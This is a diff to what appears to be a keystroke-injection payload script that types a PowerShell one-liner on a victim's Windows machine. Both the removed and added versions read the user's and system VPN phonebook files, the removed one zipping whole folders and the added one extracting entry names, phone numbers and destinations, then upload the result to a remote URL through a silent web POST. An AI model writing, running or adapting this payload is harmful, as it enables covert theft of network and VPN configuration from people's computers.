@@ -15,10 +15,12 @@ STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
 STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
 STRING h{}}else{try{(New-Object
-STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\vpn';if(Test-Path
-STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;Copy-Item
-STRING  "$env:APPDATA\Microsoft\Network\Connections\Pbk" $o -Recurse -Force -EA 0;Get-ChildItem
-STRING  "$env:PROGRAMDATA\Microsoft\Network\Connections\Pbk" -EA 0|Copy-Item -Destination $o -Force
-STRING  -EA 0 2>$null;Compress-Archive -Path (Get-ChildItem ($o+'\*')|%{$_.FullName}) -DestinationPath
-STRING  ($env:TEMP+'\vpn.zip') -Force;UD ($env:TEMP+'\vpn.zip') 'vpn-phonebook'"
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\vpn.txt';'===
+STRING  profil VPN ==='|Out-File $o -Encoding
+STRING  utf8;$d="$env:APPDATA\Microsoft\Network\Connections\Pbk";if(Test-Path $d){Get-ChildItem $d
+STRING  -Force -EA 0|%{$_.FullName|Out-File $o -Append -Encoding utf8;Get-Content $_.FullName -EA
+STRING  0|Select-String 'EntryName|VPNStrategy|PhoneNumber|Destination'|%{$_.Line.Trim()}|Out-File $o
+STRING  -Append -Encoding utf8}}'=== profil sistem ==='|Out-File $o -Append -Encoding
+STRING  utf8;$p="$env:PROGRAMDATA\Microsoft\Network\Connections\Pbk";if(Test-Path $p){Get-ChildItem $p
+STRING  -EA 0|%{$_.Name|Out-File $o -Append -Encoding utf8}}UD $o 'vpn-profiles'"
 ENTER
